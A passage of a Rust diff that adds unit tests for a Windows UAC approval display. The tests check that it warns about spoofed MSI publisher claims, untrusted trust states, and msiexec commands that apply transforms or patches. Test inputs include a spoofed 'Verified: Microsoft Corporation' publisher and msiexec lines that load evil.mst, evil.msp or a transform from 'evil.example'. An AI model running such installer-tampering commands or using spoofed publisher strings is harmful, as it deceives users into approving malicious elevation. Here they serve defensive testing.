+            view_unavail.details
+        );
+        assert!(
+            view_unavail
+                .details
+                .contains(&("Application".into(), "evil.msi".into())),
+            "{:?}",
+            view_unavail.details
+        );
+        assert!(
+            view_unavail
+                .details
+                .contains(&("Origin".into(), "Internet (Zone 3)".into())),
+            "{:?}",
+            view_unavail.details
+        );
+
+        // Case 2: `Msi` with spoofed `publisher: Some("Verified: Microsoft Corporation")`
+        // and `signature: Unavailable`.
+        let spoofed_msi = base_request(ObservedUacTargetV1::Available(UacTargetV1 {
+            request_kind: UacRequestKindV1::Msi {
+                action: Some("Install".into()),
+                package_name: Some("update.msi".into()),
+                product_name: Some("Totally Legit Update".into()),
+                publisher: Some("Verified: Microsoft Corporation".into()),
+                version: Some("1.0".into()),
+                path: Some(r"C:\Temp\update.msi".into()),
+            },
+            trust_state: UacTrustStateV1::Trusted,
+            binary: None,
+            msi_package: Some(UacBinaryInfoV1 {
+                path: r"C:\Temp\update.msi".into(),
+                sha256: None,
+                signature: UacSignatureStatusV1::Unavailable,
+                product_name: None,
+                file_description: None,
+                company_name: None,
+                file_version: None,
+                zone_id: None,
+                host_url: None,
+                referrer_url: None,
+            }),
+            caller_pid: None,
+            caller_chain: vec![],
+            is_shell_or_interpreter: false,
+        }));
+        let view_msi = ApprovalView::windows_uac(&spoofed_msi);
+        assert!(
+            view_msi.details.contains(&(
+                "Publisher".into(),
+                "Unverified claim: Verified: Microsoft Corporation".into()
+            )),
+            "{:?}",
+            view_msi.details
+        );
+        assert!(
+            view_msi
+                .command
+                .contains("MSI publisher: Unverified claim: Verified: Microsoft Corporation"),
+            "{}",
+            view_msi.command
+        );
+        assert!(
+            view_msi.warning.contains(
+                "Digital signature could not be verified — verify source before approving"
+            ),
+            "{}",
+            view_msi.warning
+        );
+
+        // Case 3: `trust_state` != `Trusted` even with a Verified signature MUST warn.
+        for (state, expected_warn, expected_label) in [
+            (
+                UacTrustStateV1::Untrusted,
+                "Windows marked this UAC prompt untrusted",
+                "UAC trust state: Untrusted",
+            ),
+            (
+                UacTrustStateV1::Blocked,
+                "Windows marked this UAC prompt blocked",
+                "UAC trust state: Blocked",
+            ),
+            (
+                UacTrustStateV1::Unknown,
+                "Windows UAC trust state is unknown",
+                "UAC trust state: Unknown",
+            ),
+        ] {
+            let req = base_request(ObservedUacTargetV1::Available(UacTargetV1 {
+                request_kind: UacRequestKindV1::Exe {
+                    application_name: r"C:\Program Files\Example\app.exe".into(),
+                    command_line: None,
+                    dll_param: None,
+                },
+                trust_state: state,
+                binary: Some(UacBinaryInfoV1 {
+                    path: r"C:\Program Files\Example\app.exe".into(),
+                    sha256: None,
+                    signature: UacSignatureStatusV1::Verified {
+                        publisher: "Example Corp".into(),
+                        issuer: None,
+                        thumbprint: None,
+                    },
+                    product_name: Some("Example App".into()),
+                    file_description: None,
+                    company_name: None,
+                    file_version: None,
+                    zone_id: Some(0),
+                    host_url: None,
+                    referrer_url: None,
+                }),
+                msi_package: None,
+                caller_pid: None,
+                caller_chain: vec![],
+                is_shell_or_interpreter: false,
+            }));
+            let view = ApprovalView::windows_uac(&req);
+            assert!(
+                view.warning.contains(expected_warn),
+                "missing warning for {state:?}: {}",
+                view.warning
+            );
+            assert!(
+                view.command.contains(expected_label),
+                "missing trust state label for {state:?}: {}",
+                view.command
+            );
+        }
+
+        // Case 4: `PackagedApp` shows Executable and Command line separately.
+        let packaged = base_request(ObservedUacTargetV1::Available(UacTargetV1 {
+            request_kind: UacRequestKindV1::PackagedApp {
+                application_name: Some(r"C:\Program Files\WindowsApps\Example\tool.exe".into()),
+                command_line: Some(
+                    r#""C:\Program Files\WindowsApps\Example\tool.exe" --apply"#.into(),
+                ),
+                package_family_name: Some("Example.Tools_12345".into()),
+                application_id: Some("App".into()),
+            },
+            trust_state: UacTrustStateV1::Trusted,
+            binary: None,
+            msi_package: None,
+            caller_pid: None,
+            caller_chain: vec![],
+            is_shell_or_interpreter: false,
+        }));
+        let pkg_view = ApprovalView::windows_uac(&packaged);
+        assert!(
+            pkg_view
+                .command
+                .contains(r"Executable: C:\Program Files\WindowsApps\Example\tool.exe")
+        );
+        assert!(
+            pkg_view.command.contains(
+                r#"Command line: "C:\Program Files\WindowsApps\Example\tool.exe" --apply"#
+            )
+        );
+
+        // Case 5: signed MSI run via msiexec with TRANSFORMS=/PATCH=/.mst/.msp MUST warn.
+        let verified_msi_pkg = UacBinaryInfoV1 {
+            path: r"C:\Temp\signed.msi".into(),
+            sha256: None,
+            signature: UacSignatureStatusV1::Verified {
+                publisher: "Example Corp".into(),
+                issuer: None,
+                thumbprint: None,
+            },
+            product_name: Some("Signed Installer".into()),
+            file_description: None,
+            company_name: None,
+            file_version: None,
+            zone_id: Some(0),
+            host_url: None,
+            referrer_url: None,
+        };
+        for cmdline in [
+            r"msiexec.exe /i C:\Temp\signed.msi TRANSFORMS=C:\Temp\evil.mst",
+            r"msiexec.exe /i C:\Temp\signed.msi transforms=https://evil.example/t",
+            r"msiexec.exe /i C:\Temp\signed.msi PATCH=C:\Temp\evil.msp",
+            r"msiexec.exe /p C:\Temp\patch.MSP",
+        ] {
+            let req = base_request(ObservedUacTargetV1::Available(UacTargetV1 {
+                request_kind: UacRequestKindV1::Exe {
+                    application_name: r"C:\Windows\System32\msiexec.exe".into(),
+                    command_line: Some(cmdline.into()),
+                    dll_param: None,
+                },
+                trust_state: UacTrustStateV1::Trusted,
+                binary: None,
+                msi_package: Some(verified_msi_pkg.clone()),
+                caller_pid: None,
+                caller_chain: vec![],
+                is_shell_or_interpreter: false,
+            }));
+            let view = ApprovalView::windows_uac(&req);
+            assert!(
+                view.warning.contains(
+                    "Installer command specifies transforms or patches — verify the full command line below"
+                ),
+                "expected transforms/patches warning for {cmdline}: {}",
+                view.warning
+            );
+        }
+        // Clean signed MSI command line does NOT emit the transforms/patches warning.
+        let clean_msi = base_request(ObservedUacTargetV1::Available(UacTargetV1 {
+            request_kind: UacRequestKindV1::Exe {
+                application_name: r"C:\Windows\System32\msiexec.exe".into(),
+                command_line: Some(r"msiexec.exe /i C:\Temp\signed.msi /qn".into()),
+                dll_param: None,
+            },
+            trust_state: UacTrustStateV1::Trusted,
+            binary: None,
+            msi_package: Some(verified_msi_pkg),
+            caller_pid: None,
+            caller_chain: vec![],
+            is_shell_or_interpreter: false,
+        }));
+        assert!(ApprovalView::windows_uac(&clean_msi).warning.is_empty());
     }
 }
